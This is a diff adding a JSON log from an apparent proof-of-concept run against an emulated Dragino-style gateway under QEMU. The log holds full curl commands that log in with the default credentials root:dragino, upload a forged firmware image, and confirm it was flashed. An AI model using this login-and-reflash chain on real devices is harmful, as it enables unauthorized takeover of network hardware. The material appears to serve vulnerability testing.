@@ -1,0 +1,122 @@
+{
+  "start": "2026-12-29T03:55:26+08:00",
+  "host": "127.0.0.1",
+  "host_port": 57541,
+  "guest": "10.130.1.1",
+  "guest_port": 80,
+  "steps": [
+    {
+      "time": "2026-12-29T03:55:28+08:00",
+      "event": "QEMU pid=120455 host_port=57541 qemu=iininfinfoinfo info vinfo veinfo verinfo versinfo versiinfo versioinfo version\r\n10.2.1Debian 1:10.2.1+ds-1ubuntu3.3"
+    },
+    {
+      "time": "2026-12-29T03:56:29+08:00",
+      "event": "poc-stage1-done after 61.0s"
+    },
+    {
+      "time": "2026-12-29T03:56:29+08:00",
+      "event": "flash stand-in before upgrade (64 B): 00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000"
+    },
+    {
+      "time": "2026-12-29T03:56:29+08:00",
+      "event": "1-home-noauth: curl exit=0 HTTP/1.1 401 Authorization Required bytes=188"
+    },
+    {
+      "time": "2026-12-29T03:56:30+08:00",
+      "event": "2-home-default-root: curl exit=0 HTTP/1.1 200 OK bytes=17841"
+    },
+    {
+      "time": "2026-12-29T03:56:30+08:00",
+      "event": "3-firmware-default-root: curl exit=0 HTTP/1.1 200 OK bytes=7424"
+    },
+    {
+      "time": "2026-12-29T03:56:30+08:00",
+      "event": "4-home-wrong-password: curl exit=0 HTTP/1.1 401 Authorization Required bytes=188"
+    },
+    {
+      "time": "2026-12-29T03:56:30+08:00",
+      "event": "5-upload-forged: curl exit=0 HTTP/1.1 200 OK bytes=7706"
+    },
+    {
+      "time": "2026-12-29T03:56:31+08:00",
+      "event": "poc-stage2-done after 0.5s"
+    },
+    {
+      "time": "2026-12-29T03:56:32+08:00",
+      "event": "6-proceed: curl exit=18 HTTP/1.1 200 OK bytes=6953"
+    },
+    {
+      "time": "2026-12-29T03:56:36+08:00",
+      "event": "flash stand-in now holds the forged image: 16777216 bytes dumped from 0x0e000000 5.6s after Proceed"
+    },
+    {
+      "time": "2026-12-29T03:56:38+08:00",
+      "event": "guest finished the upgrade: QEMU exited on guest reboot (rc=0)"
+    }
+  ],
+  "pid": 120455,
+  "flash_before_64B": "00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+  "http": [
+    {
+      "time": "2026-12-29T03:56:29+08:00",
+      "command": "curl -q --noproxy '*' -sS -i --raw --http1.1 --connect-timeout 5 --max-time 20 -H 'Connection: close' http://127.0.0.1:57541/cgi-bin/home.has",
+      "exit": 0,
+      "status": "HTTP/1.1 401 Authorization Required",
+      "bytes": 188,
+      "file": "1-home-noauth.http"
+    },
+    {
+      "time": "2026-12-29T03:56:30+08:00",
+      "command": "curl -q --noproxy '*' -sS -i --raw --http1.1 --connect-timeout 5 --max-time 20 -H 'Connection: close' -u root:dragino http://127.0.0.1:57541/cgi-bin/home.has",
+      "exit": 0,
+      "status": "HTTP/1.1 200 OK",
+      "bytes": 17841,
+      "file": "2-home-default-root.http"
+    },
+    {
+      "time": "2026-12-29T03:56:30+08:00",
+      "command": "curl -q --noproxy '*' -sS -i --raw --http1.1 --connect-timeout 5 --max-time 20 -H 'Connection: close' -u root:dragino http://127.0.0.1:57541/cgi-bin/system-firmware.has",
+      "exit": 0,
+      "status": "HTTP/1.1 200 OK",
+      "bytes": 7424,
+      "file": "3-firmware-default-root.http"
+    },
+    {
+      "time": "2026-12-29T03:56:30+08:00",
+      "command": "curl -q --noproxy '*' -sS -i --raw --http1.1 --connect-timeout 5 --max-time 20 -H 'Connection: close' -u root:wrongpassword http://127.0.0.1:57541/cgi-bin/home.has",
+      "exit": 0,
+      "status": "HTTP/1.1 401 Authorization Required",
+      "bytes": 188,
+      "file": "4-home-wrong-password.http"
+    },
+    {
+      "time": "2026-12-29T03:56:30+08:00",
+      "command": "curl -q --noproxy '*' -sS -i --raw --http1.1 --connect-timeout 5 --max-time 20 -H 'Connection: close' -u root:dragino -F 'uploadfile=@forged.bin;filename=forged.bin' -F BUTTON=Upload http://127.0.0.1:57541/cgi-bin/system-firmware.has",
+      "exit": 0,
+      "status": "HTTP/1.1 200 OK",
+      "bytes": 7706,
+      "file": "5-upload-forged.http"
+    },
+    {
+      "time": "2026-12-29T03:56:32+08:00",
+      "command": "curl -q --noproxy '*' -sS -i --raw --http1.1 --connect-timeout 5 --max-time 90 -H 'Connection: close' -u root:dragino -F BUTTON=Proceed http://127.0.0.1:57541/cgi-bin/system-firmware.has",
+      "exit": 18,
+      "status": "HTTP/1.1 200 OK",
+      "bytes": 6953,
+      "file": "6-proceed.http"
+    }
+  ],
+  "flash_dump": {
+    "time": "2026-12-29T03:56:36+08:00",
+    "addr": "0x0e000000",
+    "size": 16777216,
+    "seconds_after_proceed": 5.62,
+    "sha256": "fd537caa45126b029a11a3dc49796a69ffb10c88944bb245e8e56885196d833b",
+    "forged_prefix_equal": true,
+    "forged_sha256": "845cd18a6eec4fed637fc35da48c48e1bca6a03aec96057965947b72cf329cc1",
+    "tail_all_ff": false
+  },
+  "end": "2026-12-29T03:56:38+08:00",
+  "qemu_exit": 0,
+  "elapsed_s": 71.7
+}
